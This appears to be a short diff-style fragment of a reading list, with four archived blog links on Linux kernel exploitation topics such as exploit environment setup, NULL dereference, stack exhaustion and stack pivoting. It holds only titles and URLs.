+2.  [Linux Kernel Exploit Environment](https://web.archive.org/web/20190421131414/http://tacxingxing.com/2018/02/15/linuxkernelexploit-huan-jing-da-jian/)
+3.  [Linux-Kernel-Exploit NULL dereference](https://web.archive.org/web/20190421131414/http://tacxingxing.com/2018/02/22/linuxkernelexploit-null-dereference/)
+4.  [Linux 栈耗尽](https://web.archive.org/web/20190421131414/http://tacxingxing.com/2018/12/10/linux-zhan-hao-jin-2/)
+5.  [Stack Pivot](https://web.archive.org/web/20190421131414/http://tacxingxing.com/2017/05/10/stack-pivot/)
